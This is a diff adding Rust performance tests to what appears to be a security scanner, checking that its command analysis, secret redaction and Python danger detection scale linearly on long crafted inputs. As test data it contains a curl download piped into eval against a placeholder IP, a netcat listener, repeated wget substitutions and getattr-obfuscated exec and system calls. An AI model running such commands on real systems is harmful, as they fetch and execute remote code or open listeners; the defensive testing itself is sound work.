@@ -60,3 +60,94 @@ fn what_is_left_of_a_long_line_is_noted_and_netcat_is_still_found_in_the_part_th
     analyze_command("nc -l 4444", &Config::default());
     assert!(scanner::cutshort::take_cut_short().is_empty());
 }
+
+/// How long `work` takes for a text of `kib` KiB made by `make`, and for one twice as long.
+fn twice(kib: usize, make: &dyn Fn(usize) -> String, work: &dyn Fn(&str)) -> (Duration, Duration) {
+    let time = |size: usize| {
+        let text = make(size * 1024);
+        let began = Instant::now();
+        work(&text);
+        began.elapsed()
+    };
+    // once to warm up, so that the first measure is not the slower one for that reason
+    time(kib / 4);
+    (time(kib), time(2 * kib))
+}
+
+/// Twice the length takes about twice the time, not four times, and never long.
+fn grows_in_proportion(what: &str, kib: usize, make: &dyn Fn(usize) -> String, work: &dyn Fn(&str)) {
+    let (one, two) = twice(kib, make, work);
+    eprintln!("{what}: {kib} KiB {one:?}, {} KiB {two:?}", 2 * kib);
+    assert!(two < one * 3 + Duration::from_millis(300), "{what}: {one:?} for {kib} KiB, {two:?} for twice that");
+    assert!(two < Duration::from_secs(5), "{what}: {two:?} for {} KiB", 2 * kib);
+}
+
+/// Variables set from a download (`a1=$(wget);a2=$(wget);...`), then a command of many words.
+fn saved_downloads(size: usize) -> String {
+    let mut line = String::new();
+    let mut n = 0;
+    while line.len() < size / 2 {
+        line.push_str(&format!("a{n}=$(wget);"));
+        n += 1;
+    }
+    line.push_str("echo");
+    while line.len() < size {
+        line.push_str(" b");
+    }
+    line
+}
+
+fn repeated(pattern: &'static str) -> impl Fn(usize) -> String {
+    move |size| pattern.repeat(size / pattern.len())
+}
+
+#[test]
+fn many_variables_set_from_downloads_are_looked_up_in_proportion() {
+    let cfg = Config::default();
+    grows_in_proportion("a1=$(wget);... echo b b b", 128, &saved_downloads, &|line| {
+        analyze_command(line, &cfg);
+    });
+    // what is found is as before: a saved download that is run
+    assert!(scanner::modules::common::analyze_command("x=$(curl -s http://192.0.2.1/a); eval \"$x\"", &cfg)
+        .iter()
+        .any(|i| i.reason.contains("download")));
+}
+
+#[test]
+fn escaped_quotes_after_options_are_hidden_in_proportion() {
+    grows_in_proportion(" -\\\" repeated", 256, &repeated(" -\\\""), &|line| {
+        scanner::redact::text(line);
+    });
+    // a quoted value still ends where it did, and a secret in it is still hidden
+    let hidden = scanner::redact::text("mysql --password=\"a \\\" b\" -u root");
+    assert!(!hidden.contains("a \\\" b"), "{hidden}");
+    assert!(hidden.ends_with(" -u root"), "{hidden}");
+}
+
+#[test]
+fn nested_getattr_calls_are_read_in_proportion() {
+    use scanner::modules::persistence::pycode::dangers;
+    grows_in_proportion("getattr( repeated", 256, &repeated("getattr("), &|source| {
+        dangers(source);
+    });
+    // many lines with findings: each is said once, in proportion too
+    grows_in_proportion("a finding on every line", 256, &repeated("exec(x)\n"), &|source| {
+        dangers(source);
+    });
+    let found = dangers("import os\ngetattr(os, 'sys' + 'tem')('id')\ngetattr(__builtins__, 'exec')(x)\n");
+    assert!(found.contains(&(1, "picks what it uses while running")), "{found:?}");
+    assert!(found.contains(&(2, "runs text as code")), "{found:?}");
+}
+
+#[test]
+fn combined_patterns_are_analyzed_and_hidden_in_proportion() {
+    let cfg = Config::default();
+    for pattern in
+        ["a=$(wget); -\\\" getattr(", "nc $(curl) -\\\" ", "' -\\\" `wget` a|", "--password \"$(", "<(wget) $a ${a} "]
+    {
+        grows_in_proportion(pattern, 128, &repeated(pattern), &|line| {
+            analyze_command(line, &cfg);
+            scanner::redact::text(line);
+        });
+    }
+}
